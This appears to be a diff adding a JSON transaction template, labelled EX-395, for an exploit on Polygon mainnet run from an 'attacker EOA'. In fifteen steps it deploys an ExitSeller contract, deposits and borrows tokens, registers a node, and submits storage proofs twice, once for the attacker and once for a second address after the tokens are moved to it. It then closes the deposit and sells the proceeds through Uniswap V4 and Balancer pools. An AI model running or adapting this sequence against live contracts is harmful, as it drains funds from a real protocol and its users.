@@ -1,0 +1,21 @@
+{
+  "note": "EX-395 transaction template. Proof constants (FILE_A/FILE_B, roots, ECDSA signatures, size2, ProofData.B) are generated dynamically by prepare.py from RPC_URL/PRIVATE_KEY and the current parent blockhash; do not reuse stale proof data. Primary path is ./run.sh (forge script). First tx deploys ExitSeller; subsequent txs call the listed functions from the fresh attacker EOA A.",
+  "chainId": 137,
+  "transactions": [
+    {"step": 1, "kind": "contract_creation", "contract": "ExitSeller", "value": "0x0", "note": "Deploy src/ExitSeller.sol (no constructor args); address becomes seller."},
+    {"step": 2, "kind": "call", "to": "0x081Ec4c0e30159C8259BAD8F4887f83010a681DC", "function": "approve(address,uint256)", "args": ["0x1a9b54A3075119f1546C52cA0940551A6ce5d2D0", "max"], "note": "USDT approve/buy is only needed if A lacks 25 DE: USDT.approve(seller, 20000), seller.buyDeWithUsdt(20000, A) after optional WPOL swap."},
+    {"step": 3, "kind": "call", "to": "0x4d37D386462D16e25079E5c6d24f5176E64C4118", "function": "makeDeposit(uint256)", "args": ["25000000000000000000"], "note": "Deposits 25 DE; ecrecover-independent."},
+    {"step": 4, "kind": "call", "to": "0x1a9b54A3075119f1546C52cA0940551A6ce5d2D0", "function": "approve(address,uint256)", "args": ["0x0F872713510626ECAfA51B8fb4c6c5D969840856", "max"]},
+    {"step": 5, "kind": "call", "to": "0x0F872713510626ECAfA51B8fb4c6c5D969840856", "function": "Borrow(uint256,uint256,uint256)", "args": ["75000000000000000000", "3600", "max"]},
+    {"step": 6, "kind": "call", "to": "0x9e8e137DCFd05aEC8208D379c5f5792b7aCf65c1", "function": "createNode(uint8[4],uint16)", "args": ["[127,0,0,1]", "4000"]},
+    {"step": 7, "kind": "call", "to": "0x4d37D386462D16e25079E5c6d24f5176E64C4118", "function": "sendProof(address,uint32,bytes32,uint64,uint64,bytes,bytes,bytes32[])", "args": ["A", "ProofData.PROOF_BLOCK", "ProofData.ROOT_A()", "ProofData.SIZE1", "0", "ProofData.SIG_A()", "ProofData.FILE_A()", "ProofData.PROOF_A()"]},
+    {"step": 8, "kind": "call", "to": "0x1a9b54A3075119f1546C52cA0940551A6ce5d2D0", "function": "transfer(address,uint256)", "args": ["ProofData.B", "TBY.balanceOf(A) - 1000000000000000"]},
+    {"step": 9, "kind": "call", "to": "0x4d37D386462D16e25079E5c6d24f5176E64C4118", "function": "sendProofFrom(address,address,uint32,bytes32,uint64,uint64,bytes,bytes,bytes32[])", "args": ["A", "ProofData.B", "ProofData.PROOF_BLOCK", "ProofData.ROOT_B()", "ProofData.SIZE2", "0", "ProofData.SIG_B()", "ProofData.FILE_B()", "ProofData.PROOF_B()"]},
+    {"step": 10, "kind": "call", "to": "0x4d37D386462D16e25079E5c6d24f5176E64C4118", "function": "closeDeposit()", "args": []},
+    {"step": 11, "kind": "call", "to": "ExitSeller", "function": "sellV4Usdt(uint256,address)", "args": ["deBalance * 8558 / 10000", "A"]},
+    {"step": 12, "kind": "call", "to": "ExitSeller", "function": "sellBal(bytes32,uint256,address)", "args": ["0xe3cabafd5a6add5f63ab00df175e951af7f9835e000200000000000000000e54", "deBalance * 1096 / 10000", "A"]},
+    {"step": 13, "kind": "call", "to": "ExitSeller", "function": "sellBal(bytes32,uint256,address)", "args": ["0xda53afe8ca5f935e19d1af46d7524460cea09862000200000000000000000c9a", "deBalance * 338 / 10000", "A"]},
+    {"step": 14, "kind": "call", "to": "ExitSeller", "function": "sellV4Pol(uint256,address)", "args": ["deBalance * 8 / 10000", "A"]},
+    {"step": 15, "kind": "call", "to": "ExitSeller", "function": "swapWpolToUsdt(uint256,uint256,address)", "args": ["WPOL.balanceOf(A)", "0", "A"]}
+  ]
+}
